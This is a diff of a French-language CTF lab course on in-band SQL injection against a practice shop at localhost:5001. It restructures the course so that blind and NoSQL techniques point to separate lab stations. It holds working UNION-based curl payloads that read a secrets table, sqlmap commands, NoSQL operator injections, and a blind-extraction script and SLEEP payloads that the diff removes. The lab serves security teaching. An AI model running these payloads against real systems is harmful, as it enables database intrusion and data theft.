@@ -1,6 +1,13 @@
-# SQL Injection (SQLi)
+# SQL Injection (SQLi) — In-Band
 
 Challenge cible : **http://localhost:5001/** (boutique). Formulaire de connexion sur `/`, recherche produit sur `/products?search=`.
+
+> Ce poste couvre l'injection **in-band** (error-based et UNION-based) — le résultat de
+> l'injection est directement visible dans la réponse. Les autres familles de SQLi ont chacune
+> leur propre poste dédié, avec un flag distinct à obtenir avec LA technique correspondante :
+> **blind boolean** → poste "Le Configurateur" (`courses/01b-sqli-blind-boolean.md`),
+> **blind time-based** → poste "Vérificateur de coupon" (`courses/01c-sqli-blind-time.md`),
+> **NoSQL (MongoDB)** → poste "API nouvelle génération" (`courses/01d-sqli-nosql-injection.md`).
 
 ## Résumé
 
@@ -11,17 +18,21 @@ Une injection SQL survient quand une application insère ton texte directement d
 ### In-band (la plus simple)
 Le résultat de l'injection apparaît directement dans la réponse HTTP. Deux variantes : **error-based** (le message d'erreur SQL renvoyé par le serveur révèle des données) et **UNION-based** (on greffe un `UNION SELECT` qui ajoute les données voulues au résultat normal).
 
-### Blind (aveugle)
-Aucune donnée ni erreur n'apparaît dans la réponse, seulement un signal binaire. **Boolean-based** : la page change (ou pas) selon qu'une condition est vraie ou fausse. **Time-based** : on force un délai (`SLEEP()`) et on mesure le temps de réponse — utile quand même le comportement de la page ne change pas.
+### Blind (aveugle) — postes dédiés
+Aucune donnée ni erreur n'apparaît dans la réponse, seulement un signal binaire. **Boolean-based** :
+la page change (ou pas) selon qu'une condition est vraie ou fausse — pratique-le sur le poste
+"Le Configurateur". **Time-based** : on force un délai (`SLEEP()`) et on mesure le temps de
+réponse, utile quand même le comportement de la page ne change pas — pratique-le sur le poste
+"Vérificateur de coupon". Les commandes détaillées sont dans leurs cours respectifs, pas ici.
 
 ### Out-of-band (OOB)
-La donnée volée ne repart ni dans la réponse ni par un délai, mais par un canal séparé : le SGBD est forcé à faire une requête DNS ou HTTP vers un serveur que l'attaquant contrôle (ex: `UTL_HTTP` sur Oracle, `xp_dirtree` sur MSSQL), et la donnée volée est encodée dans ce nom de domaine. Rare, utilisé quand in-band et blind sont tous les deux impossibles.
+La donnée volée ne repart ni dans la réponse ni par un délai, mais par un canal séparé : le SGBD est forcé à faire une requête DNS ou HTTP vers un serveur que l'attaquant contrôle (ex: `UTL_HTTP` sur Oracle, `xp_dirtree` sur MSSQL), et la donnée volée est encodée dans ce nom de domaine. Rare, utilisé quand in-band et blind sont tous les deux impossibles. Pas de poste dédié dans ce lab (nécessite une infra DNS/HTTP externe à contrôler).
 
 ### Second-order
 Le payload est stocké sans danger lors de la première requête (ex: un nom d'utilisateur à l'inscription), puis réutilisé tel quel, sans nouvel échappement, dans une requête SQL différente plus tard (ex: un export admin). L'injection "dort" entre les deux.
 
-### NoSQL injection (apparentée)
-Même logique sur des bases non-SQL (MongoDB...) : au lieu de casser une syntaxe SQL, on injecte des opérateurs (`{"$ne": null}`, `{"$gt": ""}`) via des champs JSON pour contourner un contrôle d'authentification ou un filtre.
+### NoSQL injection — poste dédié
+Même logique sur des bases non-SQL (MongoDB...) : au lieu de casser une syntaxe SQL, on injecte des opérateurs (`{"$ne": null}`, `{"$gt": ""}`) via des champs JSON pour contourner un contrôle d'authentification ou un filtre. Pratique-le sur le poste "API nouvelle génération".
 
 ## Comment ça marche
 
@@ -87,49 +98,16 @@ En une ligne :
 curl -s "http://localhost:5001/products?search=' UNION SELECT label,value,3,4 FROM secrets-- -"
 ```
 
-## 4. Blind Boolean-Based (si rien ne s'affiche directement)
+## 4. Pas de résultat visible ? Passe en blind
 
-Comparer deux réponses :
+Si `UNION SELECT` ne fonctionne pas (nombre de colonnes incompatible, résultat non affiché) et
+qu'aucune erreur SQL n'apparaît, l'injection existe peut-être quand même — simplement pas en
+in-band. Va pratiquer l'extraction sur les postes dédiés : "Le Configurateur" (boolean-based,
+`courses/01b-sqli-blind-boolean.md`) et "Vérificateur de coupon" (time-based,
+`courses/01c-sqli-blind-time.md`), qui isolent chacune de ces deux techniques sans possibilité
+de triche par in-band.
 
-```
-' AND 1=1-- -   (vrai -> page normale)
-' AND 1=2-- -   (faux -> page différente / vide)
-```
-
-Extraire caractère par caractère :
-
-```
-' AND substr((SELECT value FROM secrets LIMIT 1),1,1)='C'-- -
-```
-
-Script pour automatiser (adapter l'URL/paramètre) :
-
-```bash
-for i in $(seq 1 40); do
-  for c in {a..z} {A..Z} {0..9} '_' '{' '}'; do
-    r=$(curl -s "http://localhost:5001/products?search=' AND substr((SELECT value FROM secrets LIMIT 1),$i,1)='$c'-- -" | grep -c "Casque")
-    if [ "$r" -gt 0 ]; then echo -n "$c"; break; fi
-  done
-done
-```
-
-## 5. Blind Time-Based (si aucune différence visible, même booléenne)
-
-Sur SQLite : pas de `SLEEP()` natif, mais sur MySQL/Postgres classiques :
-
-```sql
-' AND SLEEP(5)-- -                         -- MySQL
-'; SELECT pg_sleep(5)-- -                  -- PostgreSQL
-' AND IF(1=1,SLEEP(5),0)-- -               -- MySQL conditionnel
-```
-
-Mesurer le temps de réponse :
-
-```bash
-time curl -s "http://localhost:5001/products?search=test' AND SLEEP(5)-- -"
-```
-
-## 6. Automatiser avec sqlmap
+## 5. Automatiser avec sqlmap
 
 ```bash
 sqlmap -u "http://localhost:5001/products?search=test" --batch --dbs
@@ -143,7 +121,7 @@ Sur le formulaire de login (POST) :
 sqlmap -u "http://localhost:5001/" --data="username=admin&password=x" --batch
 ```
 
-## 7. Commentaires et contournement de filtres
+## 6. Commentaires et contournement de filtres
 
 | Moteur | Commentaire |
 |---|---|
